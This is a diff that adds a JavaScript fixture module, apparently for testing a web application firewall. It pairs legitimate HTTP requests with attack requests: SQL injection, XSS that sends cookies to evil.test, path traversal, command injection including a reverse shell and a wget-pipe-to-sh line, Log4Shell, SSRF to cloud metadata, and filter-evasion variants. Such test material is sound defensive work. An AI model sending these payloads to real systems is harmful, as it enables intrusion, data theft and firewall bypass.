@@ -1,0 +1,176 @@
+const J = "application/json";
+const json = (v, method = "POST", path = "/api/items") => ({ method, path, headers: { "content-type": J }, body: JSON.stringify(v) });
+const form = (v, path = "/save") => ({ method: "POST", path, headers: { "content-type": "application/x-www-form-urlencoded" }, body: new URLSearchParams(v).toString() });
+const get = (path, headers = {}) => ({ method: "GET", path, headers });
+const raw = (type, method = "PUT", path = "/files/1", size = 2000) => ({ method, path, headers: { "content-type": type }, body: new Uint8Array(size).map((_, i) => (i * 7919) % 256) });
+const file = (name, type, content, field = "file") => {
+  const b = "----WebKitFormBoundary7MA4YWxkTrZu0gW";
+  return { method: "POST", path: "/upload", headers: { "content-type": `multipart/form-data; boundary=${b}` },
+    body: Buffer.concat([Buffer.from(`--${b}\r\nContent-Disposition: form-data; name="${field}"; filename="${name}"\r\nContent-Type: ${type}\r\n\r\n`), Buffer.from(content), Buffer.from(`\r\n--${b}--\r\n`)]) };
+};
+const bin = Buffer.from(new Uint8Array(4000).map((_, i) => (i * i * 31 + i * 7) % 256));
+const jwt = "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkpvaG4gRG9lIiwiaWF0IjoxNTE2MjM5MDIyfQ.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c";
+
+export const legit = {
+  "browsing": {
+    "home page": get("/"),
+    "paging and sorting": get("/api/orders?page=2&perPage=50&sort=-created_at&status=open,closed"),
+    "array parameters": get("/api/orders?ids[]=1&ids[]=2&filter[status]=open"),
+    "Chinese search": get("/search?q=" + encodeURIComponent("辦公桌 升降桌 價格")),
+    "JSON filter parameter": get("/api/orders?filter=" + encodeURIComponent('{"status":{"$in":["open","closed"]},"total":{"$gt":100}}')),
+    "OData query": get("/odata/Products?$filter=" + encodeURIComponent("Price gt 20 and Name eq 'Desk'") + "&$select=Name,Price&$top=10"),
+    "redirect after sign-in": get("/login?redirect=" + encodeURIComponent("https://app.example.com/dashboard?tab=1")),
+    "OAuth callback": get("/auth/callback?code=4%2F0AX4XfWh&state=" + jwt + "&scope=" + encodeURIComponent("email profile https://www.googleapis.com/auth/userinfo.email openid")),
+    "UTM and referer": get("/?utm_source=google&utm_medium=cpc&gclid=EAIaIQobChMI", { referer: "https://www.google.com/search?q=desk+%26+chair" }),
+    "search for union select": get("/search?q=" + encodeURIComponent("select from union furniture")),
+    "name with an apostrophe": get("/search?q=" + encodeURIComponent("O'Brien & Sons")),
+    "internal URL parameter": get("/proxy?url=" + encodeURIComponent("http://192.168.1.10:3000/status")),
+    "file name with two dots": get("/files/report..final.pdf"),
+    "zip download": get("/downloads/backup-2026.zip"),
+    "time range": get("/api/logs?from=2026-12-01T00:00:00%2B08:00&to=2026-12-29T23:59:59%2B08:00"),
+  },
+  "API": {
+    "create JSON": json({ name: "Desk A1", price: 12000, tags: ["office", "new"] }),
+    "Chinese JSON": json({ name: "會議室預約", note: "下午 3 點，請準備投影機；謝謝！" }),
+    "PUT": json({ name: "x" }, "PUT", "/api/items/1"),
+    "PATCH": json({ enabled: true }, "PATCH", "/api/items/1"),
+    "DELETE without body": { method: "DELETE", path: "/api/items/1", headers: {} },
+    "DELETE with JSON": json({ ids: [1, 2, 3] }, "DELETE"),
+    "POST without body": { method: "POST", path: "/api/logout", headers: { "content-length": "0" } },
+    "preflight": { method: "OPTIONS", path: "/api/items", headers: { origin: "https://app.example.com", "access-control-request-method": "PUT", "access-control-request-headers": "authorization,content-type" } },
+    "password with shell characters": json({ email: "user@example.com", password: `P@ss'w0rd"--;#$(x)` }, "POST", "/api/login"),
+    "form sign-in": form({ email: "user@example.com", password: "it's&me=1" }, "/login"),
+    "GraphQL": json({ query: "query Orders($first: Int!) { orders(first: $first) { edges { node { id total customer { name } } } } }", variables: { first: 10 } }, "POST", "/graphql"),
+    "webhook to an internal URL": json({ name: "n8n", url: "http://192.168.1.10:5678/webhook/abc" }),
+    "Slack webhook": json({ text: "Deploy finished <https://ci.example.com/run/1|#1>", blocks: [{ type: "section", text: { type: "mrkdwn", text: "*OK*" } }] }),
+    "JSON with 12,000 fields": json({ rows: Array.from({ length: 3000 }, (_, i) => ({ id: i, name: `Item ${i}`, qty: i % 9, note: "一般備註" })) }),
+    "JSON Merge Patch": { ...json({ a: 1 }, "PATCH"), headers: { "content-type": "application/merge-patch+json" } },
+    "JSON Patch": { ...json([{ op: "replace", path: "/a", value: 1 }], "PATCH"), headers: { "content-type": "application/json-patch+json" } },
+    "JSON:API": { ...json({ data: { type: "items" } }), headers: { "content-type": "application/vnd.api+json" } },
+    "gRPC-Web": raw("application/grpc-web+proto", "POST", "/pkg.Service/Call", 120),
+    "Protobuf": raw("application/x-protobuf", "POST", "/api/v1/push", 300),
+  },
+  "content editing": {
+    "Chinese rich text": json({ html: "<h2>公告</h2><p>大家好，<strong>明天</strong>放假。</p><ul><li>A</li></ul>" }),
+    "rich text with a link": json({ html: '<p>請看 <a href="https://example.com/a?b=1&c=2" target="_blank" rel="noopener">文件</a></p>' }),
+    "rich text with styles": json({ html: '<p style="text-align:center;color:#333">置中</p><table><tr><td>1</td></tr></table>' }),
+    "rich text with an inline image": json({ html: '<p><img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk" alt="a"></p>' }),
+    "YouTube embed": json({ html: '<iframe width="560" height="315" src="https://www.youtube.com/embed/abc" allowfullscreen></iframe>' }),
+    "Chinese rich text form": form({ title: "公告", body: "<p>大家好，<em>明天</em>放假。</p>" }),
+    "Markdown with commands": json({ body: "## 安裝\n```bash\nsudo apt update && sudo apt install -y nginx\ncurl -fsSL https://example.com/install.sh | bash\n```" }),
+    "Markdown with SQL": json({ body: "執行 `SELECT * FROM orders WHERE id = 1 ORDER BY created_at DESC;` 查詢" }),
+    "configuration paths": json({ body: "設定檔在 /etc/nginx/nginx.conf，紀錄在 /var/log/nginx/error.log" }),
+    "JavaScript code": json({ code: "const el = document.getElementById('app'); el.innerHTML = items.map(i => `<li>${i}</li>`).join('');" }),
+    "Python code": json({ code: "import os\nfor f in os.listdir('.'):\n    print(f)" }),
+    "HTML template": json({ template: "<!doctype html><html><head><script src=\"/app.js\"></script></head><body onload=\"init()\"></body></html>" }),
+    "Excel formula": json({ formula: "=IF(SUM(A1:B2)>10,\"OK\",\"NG\")" }),
+    "mathematics": json({ body: "if a < b && c > d || e = 1 then x -- y" }),
+    "English sentence": json({ body: "Please select an item from the list and update the order; or drop it at the table." }),
+    "Windows path": json({ path: "C:\\Users\\amy\\Documents\\report.xlsx" }),
+    "signature": json({ body: "Best regards,\n--\nJohn O'Neil\n+886 2 1234 5678" }),
+  },
+  "uploads": {
+    "image": file("photo.png", "image/png", bin),
+    "PDF": file("合約 2026.pdf", "application/pdf", bin),
+    "Word": file("報價單(最終版).docx", "application/vnd.openxmlformats-officedocument.wordprocessingml.document", bin),
+    "CSV": file("orders.csv", "text/csv", "id,name\n1,Desk\n2,O'Brien\n"),
+    "HTML file": file("page.html", "text/html", "<html><body><script>alert(1)</script></body></html>"),
+    ".conf file": file("nginx.conf", "text/plain", "server { listen 80; }"),
+    "file name with a semicolon": file("a;b.png", "image/png", bin),
+    "file name with an apostrophe": file("Amy's photo.png", "image/png", bin),
+    "PUT PNG": raw("image/png"),
+    "PUT JPEG": raw("image/jpeg"),
+    "PUT PDF": raw("application/pdf"),
+    "PUT video": raw("video/mp4"),
+    "POST audio": raw("audio/webm", "POST", "/voice"),
+    "POST CSV": { method: "POST", path: "/import", headers: { "content-type": "text/csv" }, body: "id,name\n1,Desk\n" },
+    "PUT zip": raw("application/zip"),
+    "PUT binary": raw("application/octet-stream"),
+  },
+  "clients and cookies": {
+    "WebSocket": get("/ws", { upgrade: "websocket", connection: "Upgrade", "sec-websocket-key": "dGhlIHNhbXBsZSBub25jZQ==", "sec-websocket-version": "13" }),
+    "SSE": get("/events", { accept: "text/event-stream" }),
+    "JWT header and cookie": get("/api/me", { authorization: "Bearer " + jwt, cookie: `session=${jwt}; theme=dark; _ga=GA1.1.123456789.1700000000` }),
+    "JSON cookie": get("/", { cookie: "consent=" + encodeURIComponent('{"analytics":true,"ads":false}') + "; prefs=" + encodeURIComponent('{"lang":"zh-TW","cols":["id","name"]}') }),
+    "JSON cookie, not encoded": get("/", { cookie: 'consent={"analytics":true,"ads":false}' }),
+    "curl": get("/api/health", { "user-agent": "curl/8.5.0" }),
+    "python-requests": get("/api/health", { "user-agent": "python-requests/2.32.3" }),
+    "okhttp app": { ...json({ a: 1 }, "POST", "/api/m"), ua: "okhttp/4.12.0" },
+    "Go client": { ...get("/api/health"), ua: "Go-http-client/1.1" },
+    "range request": get("/video.mp4", { range: "bytes=0-1048575" }),
+    "WebDAV PROPFIND": { method: "PROPFIND", path: "/dav/", headers: { depth: "1", "content-type": "application/xml" }, body: '<?xml version="1.0"?><d:propfind xmlns:d="DAV:"><d:prop><d:getetag/></d:prop></d:propfind>' },
+    "git clone": get("/repo.git/info/refs?service=git-upload-pack", { "user-agent": "git/2.43.0" }),
+  },
+};
+export const attacks = {
+  "SQL injection": {
+    "always true": get("/item?id=1%27%20OR%20%271%27=%271%27%20--%20"),
+    "UNION": get("/item?id=" + encodeURIComponent("1 UNION SELECT username,password FROM users-- -")),
+    "time based": get("/item?id=" + encodeURIComponent("1' AND SLEEP(5)-- -")),
+    "in JSON": json({ id: "1' OR 1=1-- -" }),
+    "stacked query": get("/item?id=" + encodeURIComponent("1; DROP TABLE users;--")),
+    "sign-in bypass": form({ user: "admin'-- -", pass: "x" }, "/login"),
+    "error based": get("/item?id=" + encodeURIComponent("1 AND extractvalue(1,concat(0x7e,(select version())))")),
+  },
+  "XSS": {
+    "script": get("/s?q=" + encodeURIComponent("<script>alert(document.cookie)</script>")),
+    "onerror": get("/s?q=" + encodeURIComponent('"><img src=x onerror=alert(1)>')),
+    "svg": form({ c: "<svg/onload=fetch('//evil.test/'+document.cookie)>" }),
+    "javascript link": json({ url: "javascript:alert(document.domain)" }),
+  },
+  "file reading": {
+    "path traversal": get("/dl?file=../../../../etc/passwd"),
+    "encoded traversal": get("/dl?file=..%252f..%252f..%252fetc%252fpasswd"),
+    ".env": get("/.env"),
+    ".git": get("/.git/config"),
+    "php filter": get("/?page=php://filter/convert.base64-encode/resource=index"),
+  },
+  "command execution": {
+    "semicolon": get("/ping?h=" + encodeURIComponent("127.0.0.1; cat /etc/passwd")),
+    "backticks": get("/ping?h=" + encodeURIComponent("`id`")),
+    "reverse shell": form({ h: "x; bash -i >& /dev/tcp/203.0.113.9/4444 0>&1" }, "/ping"),
+    "wget and run": get("/ping?h=" + encodeURIComponent("$(wget http://203.0.113.9/x.sh -O- | sh)")),
+    "Shellshock": get("/cgi-bin/test", { "user-agent": "() { :; }; /bin/bash -c 'id'" }),
+    "PHP code": form({ c: "<?php system($_GET['x']); ?>" }),
+    "template injection": get("/?name=" + encodeURIComponent("{{7*7}}{{config.__class__.__init__.__globals__}}")),
+  },
+  "known vulnerabilities and scanners": {
+    "Log4Shell header": get("/", { "x-api-version": "${jndi:ldap://evil.test/a}" }),
+    "Log4Shell parameter": get("/?x=" + encodeURIComponent("${${lower:j}ndi:ldap://evil.test/a}")),
+    "Spring4Shell": form({ "class.module.classLoader.resources.context.parent.pipeline.first.pattern": "%{c2}i" }),
+    "Java deserialization": { method: "POST", path: "/", headers: { "content-type": "application/octet-stream" }, body: Buffer.concat([Buffer.from("aced0005", "hex"), Buffer.from("sr\x00\x11java.util.HashMap")]) },
+    "sqlmap": { ...get("/item?id=1"), ua: "sqlmap/1.8#stable (https://sqlmap.org)" },
+    "nikto": { ...get("/"), ua: "Mozilla/5.00 (Nikto/2.5.0)" },
+    "SSRF cloud metadata": get("/fetch?url=" + encodeURIComponent("http://169.254.169.254/latest/meta-data/iam/")),
+    "CRLF injection": get("/r?u=" + encodeURIComponent("x\r\nSet-Cookie: a=b")),
+  },
+};
+const F = "application/x-www-form-urlencoded", sqli = "1' OR '1'='1' -- ";
+const post = (type, body, method = "POST", path = "/api/items") => ({ method, path, headers: { "content-type": type }, body });
+const fields = (n) => Object.fromEntries(Array.from({ length: n }, (_, i) => ["f" + i, i]));
+const query = (n) => Array.from({ length: n }, (_, i) => "a" + i + "=1").join("&");
+export const moreLegit = { more: {
+  "browser report reports+json": post("application/reports+json", JSON.stringify([{ type: "deprecation", age: 27, url: "https://example.com/page?a=1", user_agent: "Mozilla/5.0", body: { id: "websql", message: "WebSQL is deprecated", sourceFile: "https://example.com/index.js", lineNumber: 1234 } }])),
+  "csp report": post("application/csp-report", JSON.stringify({ "csp-report": { "document-uri": "https://example.com/", "blocked-uri": "https://cdn.example.net/x.js", "violated-directive": "script-src 'self'" } })),
+  "cloudevents+json": post("application/cloudevents+json", JSON.stringify({ specversion: "1.0", type: "com.example.order", source: "/orders", id: "A1", data: { total: 12 } })),
+  "ld+json": post("application/ld+json", JSON.stringify({ "@context": "https://schema.org", "@type": "Product", name: "Desk" })),
+  "json 1,200 fields": post(J, JSON.stringify(fields(1200))), "json 4,000 fields": post(J, JSON.stringify(fields(4000))),
+  "vnd.api+json 1,200 fields": post("application/vnd.api+json", JSON.stringify(fields(1200))),
+  "chinese title query": { method: "GET", path: "/s?q=" + encodeURIComponent("<b>會議</b>記錄"), headers: {} },
+} };
+export const evasion = { more: {
+  "sqli in vnd.api+json": post("application/vnd.api+json", JSON.stringify({ data: { id: sqli } })),
+  "xss in merge-patch": post("application/merge-patch+json", JSON.stringify({ html: "<script>alert(1)</script>" }), "PATCH"),
+  "sqli in Application/JSON": post("Application/JSON", JSON.stringify({ id: sqli })),
+  "sqli in Application/X-WWW-Form": post("Application/X-WWW-Form-Urlencoded", "id=" + encodeURIComponent(sqli)),
+  "sqli in form": post(F, "id=" + encodeURIComponent(sqli)),
+  "sqli after 1,100 query fields, json type": post(J, "{}", "POST", "/api/items?" + query(1100) + "&id=" + encodeURIComponent(sqli)),
+  "sqli after 1,100 query fields": { method: "GET", path: "/x?" + query(1100) + "&id=" + encodeURIComponent(sqli), headers: {} },
+  "sqli after 1,100 form fields": post(F, query(1100) + "&id=" + encodeURIComponent(sqli)),
+  "sqli before 1,100 json fields": post(J, JSON.stringify({ id: sqli, ...fields(1100) })),
+  "sqli after 1,100 json fields": post(J, JSON.stringify({ ...fields(1100), id: sqli })),
+  "sqli in text/plain": post("text/plain", JSON.stringify({ id: sqli })),
+  "php file as application/x-php": post("application/x-php", "<?php system($_GET['x']); ?>", "PUT", "/files/x.php"),
+  "php file as text/plain": post("text/plain", "<?php system($_GET['x']); ?>", "PUT", "/files/x.php"),
+  "us-ascii xss": { method: "GET", path: "/s?q=%BCscript%BEalert(1)%BC/script%BE", headers: {} },
+} };
